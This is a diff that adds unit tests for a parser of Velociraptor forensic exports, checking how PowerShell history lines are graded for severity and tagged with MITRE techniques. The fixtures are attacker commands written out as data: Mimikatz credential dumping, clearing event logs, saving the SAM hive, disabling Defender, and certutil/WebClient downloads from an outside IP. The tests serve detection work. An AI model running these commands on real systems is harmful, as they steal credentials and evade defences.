@@ -4612,3 +4612,66 @@ describe("parseVelociraptorJson — a malware-family name in a verdict title esc
     expect(severityOf(title)).toBe("Medium");
   });
 });
+
+// #4220: a command typed in a PowerShell console, collected with its history file.
+describe("parseVelociraptorJson — PowerShell console history lines", () => {
+  const ARTIFACT = "Windows.System.Powershell.PSReadline";
+  const row = (line: string, extra: object = {}) => ({
+    Stat: { Mtime: "2026-06-03T08:40:48Z" },
+    LineNum: 3,
+    Line: line,
+    Username: "jdoe",
+    OSPath:
+      "C:\\Users\\jdoe\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
+    ...extra,
+  });
+  const first = (rows: unknown, artifact?: string) =>
+    parseVelociraptorJson(JSON.stringify(rows), { artifact }).events[0];
+
+  it.each([
+    ["Invoke-Mimikatz -DumpCreds", "High"],
+    ["wevtutil cl Security", "High"],
+    ["reg save HKLM\\SAM C:\\Temp\\s.hiv", "High"],
+    ["Set-MpPreference -DisableRealtimeMonitoring $true", "High"],
+    ["(New-Object Net.WebClient).DownloadFile('http://203.0.113.5/a.bin','C:\\Temp\\a.bin')", "Medium"],
+    ["certutil -urlcache -split -f http://203.0.113.5/a.bin a.bin", "Medium"],
+    ["net user helper1 Example-Word-1 /add", "Medium"],
+    ["git add .", "Info"],
+  ])("grades %s %s", (line, severity) => {
+    expect(first([row(line, { _Source: ARTIFACT })]).severity).toBe(severity);
+  });
+
+  it("knows the row in every export shape", () => {
+    const line = "Invoke-Mimikatz";
+    const events = {
+      artifactMap: first({ [ARTIFACT]: [row(line)] }),
+      quickWins: first([row(line, { _Source: "Custom.Windows.System.Powershell.PSReadline.QuickWins" })]),
+      pathOnly: first([row(line)]),
+      fileName: first([{ LineNum: 3, Line: line, Username: "jdoe" }], ARTIFACT),
+    };
+    for (const [shape, e] of Object.entries(events)) {
+      expect(e.severity, shape).toBe("High");
+      expect(e.mitreTechniques, shape).toEqual(expect.arrayContaining(["T1003", "T1059.001"]));
+      expect(e.description, shape).toContain(line);
+    }
+  });
+
+  it("labels a discovery command and leaves it at Info", () => {
+    const e = first([row("whoami /all", { _Source: ARTIFACT })]);
+    expect(e.severity).toBe("Info");
+    expect(e.mitreTechniques).toContain("T1033");
+  });
+
+  it("leaves the uploaded file, and lines of other files, as they were", () => {
+    const upload = { ...row(""), Line: undefined, Upload: { Path: "a", Size: 10 } };
+    const others = [
+      { ...upload, _Source: `${ARTIFACT}/Upload` },
+      row("Invoke-Mimikatz", { _Source: "Custom.Lines", OSPath: "C:\\Temp\\notes.txt" }),
+      row("iex -S mix", { _Source: "Linux.Sys.BashHistory", OSPath: "/root/.bash_history" }),
+    ];
+    for (const r of others) {
+      expect(first([r]).severity).toBe("Info");
+      expect(first([r]).mitreTechniques ?? []).toEqual([]);
+    }
+  });
+});
